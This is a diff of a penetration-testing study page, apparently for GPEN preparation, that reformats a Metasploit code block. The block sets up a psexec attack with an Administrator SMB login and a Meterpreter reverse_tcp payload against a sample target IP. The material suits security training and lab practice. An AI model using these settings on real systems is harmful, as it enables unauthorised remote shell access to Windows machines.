@@ -57,13 +57,13 @@ In metasploit type the following
 
 Input the following parameters
 
-`
-set rhosts 192.168.1.2 (target machine)<br>
-set SMBUser Administrator<br>
-set SMBPass <br>
-set payload windows/x64/meterpreter/reverse_tcp<br>
+```
+set rhosts 192.168.1.2
+set SMBUser Administrator
+set SMBPass
+set payload windows/x64/meterpreter/reverse_tcp
 set lport 1234
-`
+```
 
 ![](https://github.com/btforensics/GPENBuddyT/blob/main/wiki_images/psexec.png)
 
